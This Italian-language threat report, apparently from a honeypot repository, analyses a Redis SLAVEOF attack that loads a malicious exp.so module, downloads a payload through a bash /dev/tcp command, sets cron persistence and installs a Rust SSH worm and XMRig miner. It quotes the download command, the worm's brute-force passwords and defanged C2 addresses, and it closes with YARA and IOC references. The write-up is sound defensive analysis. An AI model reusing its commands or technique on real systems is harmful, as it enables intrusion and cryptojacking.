@@ -1,0 +1,53 @@
+# 23 — Redis: SLAVEOF → modulo `exp.so` → cron → worm Rust + XMRig
+
+Catturato il 2026-12-09 (17:00–19:13 UTC) dal sensore Redis e SSH. I binari non sono nel repo.
+
+## Catena di attacco (Redis)
+1. Il client `43.135.1[.]48` invia `SLAVEOF <C2> <porta>`: il honeypot diventa replica e riceve un file via protocollo `PSYNC` (`redis-psync://`).
+2. Il file è `exp.so`, un modulo Redis; il comando `system.exec` che compare subito dopo nei log implica che sia stato caricato (`MODULE LOAD`, non visibile nei log).
+3. `system.exec bash -c "exec 6<>/dev/tcp/<C2>/<porta> && echo -n 'GET /linux' >&6 && cat 0<&6 > /tmp/<nome>"`: scarica il binario `linux` senza curl né wget, usando solo bash.
+4. In parallelo prova la persistenza: `set x "\n* * * * * <stessa riga>"` con `CONFIG SET dir` sulla cartella cron. La riga controlla ogni minuto con `ps | grep` che il processo (nome casuale di 10 caratteri) sia vivo, altrimenti riscarica ed esegue. All'eseguibile passa un argomento lungo, in codifica non decifrata (probabile configurazione cifrata, vedi sotto).
+5. L'attaccante è `43.135.1[.]48` (408 eventi nel log). Altri client Redis (`54.86.87[.]30`, `36.137.113[.]226`) sono scanner senza campione.
+
+## Campioni (25, 25 hash distinti)
+| File | SHA-256 | Cosa è |
+|---|---|---|
+| `976e3772…_redis_linux` | 976e3772ffea7499f7c119e956a5a71806f8f054caf174978fa888b254dd22a0 | ELF x86-64 statico, UPX, 1,4 MB. Worm in Rust (vedi sotto) |
+| `f12feb87…_redis_exp.so` | f12feb8785adcc2413a38e270a6867093d0fb62e08f5538f8a66d22ce60b2bd5 | Modulo Redis con `system.exec` e `system.rev` |
+| `b0e1ae6d…_ssh_xmrig-x64` | b0e1ae6d73d656b203514f498b59cbcf29f067edf6fbd3803a3de7d21960848d | XMRig 8,3 MB (musl, Alpine, GCC 13) |
+| `ceb40ebe…_ssh_.c5635.json` | ceb40ebe5c57149d4351f932632d98b02f00cb1cf168c01ef3c3687014dbde8c | Config XMRig: pool `gulf.moneroocean[.]stream:10128`, `rig-id` n87, nome `sysd`; wallet assente nel file |
+| `f6061899…_ssh_payload.bin` | f60618995532cab5ae6385cc30f49e548a221360de03d03681995ccb5307700f | Non è malware: HTML della home di 1.1.1.1, scaricato come controllo di connettività |
+| 20 × `*_redis_x.sh` | `SHA256_campioni.txt` | Riga di cron, ~530 byte, tutti diversi |
+
+### Server di distribuzione (nei 20 cron)
+| C2 (porta) | Cron |
+|---|---|
+| `8.218.74[.]162:60123` | 6 |
+| `47.242.120[.]223:60125` | 4 |
+| `47.242.16[.]134:60147` | 3 |
+| `8.218.26[.]127:60127` | 3 |
+| `203.57.109[.]214:60114` | 3 |
+| `47.83.139[.]186:60128` | 1 |
+
+Le porte sono del tipo 601xx: un'istanza per host. Non contattati.
+
+## `exp.so` (decompilato: `decompiled/redis_exp_so_f12feb87.c`)
+- Modulo standard "RedisModules-ExecuteCommand".
+- `DoCommand`: `popen(argomento, "r")` e restituisce l'output al client Redis.
+- `RevShellCommand`: `socket` + `connect` + `dup2` + `execve` (reverse shell).
+
+## `redis_linux` (UPX → Rust)
+- Impacchettato con UPX con lo stub a 64 bit. Decompresso emulando lo stub con Unicorn (`script/unupx_x86_64_emulazione.py`); OEP `0x72698c`; l'immagine ricostruita è in `redis_linux_unpacked.elf` (non nel repo) (SHA-256 `5a243ca00d2d4f0006c1d7d4df17fd091389c7ffde870211d86d727ba0bcfb0d`; non è una cattura, header ricostruito).
+- Linguaggio: Rust (tokio 1.28, `makiko` 0.2.2 per SSH client, `ed25519-dalek`, `regex`, `etherparse`). Percorsi sorgente: `src/app/{land,update,get_pub_addr}.rs`, `src/exp/{redis,ssh,sshkey_exp,handler,exp_baseinfo}.rs`, `src/transport/{tcp,rrstream}.rs`, `src/common/{enc,http}.rs`.
+- Funzioni dedotte dalle stringhe (non dalla decompilazione completa, non fatta su 6 MB di Rust senza simboli):
+  - **Diffusione:** brute force SSH con una lista incorporata di password comuni (`123456`, `admin`, `root123`, `P@55w0rd!`, `ubuntu@123` …); lettura di `~/.ssh/config`, `known_hosts` e `.bash_history` per trovare altri host; `scp` e `-i` per copiare se stesso; modulo `redis` con `system.exec "bash -c …"`.
+  - **Cambio password:** `echo "" | chpasswd` / `sudo -S chpasswd` (la password è nella configurazione, non in chiaro).
+  - **Altro:** `chmod 777 /tmp/`, `nohup bash -c "…"`, `GET /ip` per conoscere l'IP pubblico, aggiornamento autonomo (`app/update.rs`).
+  - **Configurazione:** cifrata (`common/enc.rs`); chiavi: `main_servers`, `exp_servers`, `reliable_nodes`, `self_conf`, `user_pass`, `moniotr_pass`. L'argomento lungo dei cron è presumibilmente questa configurazione. Non decifrata.
+
+## Catena SSH (stesso giorno, altra origine)
+- `23.150.4[.]29` esegue `scp` di XMRig in `/usr/lib/.cache/.sysd` e della config in `/usr/lib/.cache/.sysd.json` (nome del processo `sysd`, `huge-pages` attivo, `donate-level` 1).
+- `46.29.166[.]88` esegue un controllo di connettività verso 1.1.1.1.
+
+## Rilevamento
+Regole YARA in `../yara/redis_cron_rust_worm.yar`; IOC in `ioc_feeds/`.
